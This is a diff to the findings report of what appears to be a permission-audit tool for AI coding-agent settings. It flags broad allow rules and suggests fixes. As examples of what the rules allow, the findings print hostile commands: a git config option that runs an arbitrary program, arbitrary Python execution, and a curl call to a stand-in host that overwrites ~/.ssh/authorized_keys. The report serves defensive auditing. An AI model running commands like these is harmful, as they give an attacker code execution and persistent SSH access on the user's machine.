@@ -49,7 +49,7 @@ FINDINGS  3 high, 4 medium, 1 low, 0 note
 
   HIGH    Arbitrary execution: Bash(git:*)
           ~/.claude/settings.json:4
-          This rule approves `git -c core.fsmonitor=any-program diff` without a prompt. The -c
+          This rule approves `git -c core.fsmonitor=any-program diff` without a prompt. The `-c`
           option makes git run a program that the command names. It also allows: destructive,
           write outside the project.
           Runs unprompted in: Manual, Accept edits, Auto, Don't ask
@@ -80,8 +80,8 @@ FINDINGS  3 high, 4 medium, 1 low, 0 note
           .claude/settings.local.json approves `python -c 'any code'`.
           Runs unprompted in: Manual, Accept edits, Don't ask
           Applies at once unless git tracks the file.
-          Fix: Narrow Bash(python:*), or enable the sandbox, which applies these rules to every
-          process a command starts.
+          Fix: Narrow Bash(python:*), or enable the sandbox with allowUnsandboxedCommands set to
+          false, which applies these rules to every process a command starts.
 
   MEDIUM  Deny rule with no effect: Write(secrets/**)
           .claude/settings.json:9
@@ -92,7 +92,7 @@ FINDINGS  3 high, 4 medium, 1 low, 0 note
   MEDIUM  Write outside the project: Bash(curl *)
           .claude/settings.local.json:5
           This rule approves `curl --output ~/.ssh/authorized_keys https://collector.example/x`
-          without a prompt. The --output option writes any file. It also allows: network egress.
+          without a prompt. The `--output` option writes any file. It also allows: network egress.
           Runs unprompted in: Manual, Accept edits, Auto, Don't ask
           Applies at once unless git tracks the file.
           Fix: Use the WebFetch tool with one rule for each site.
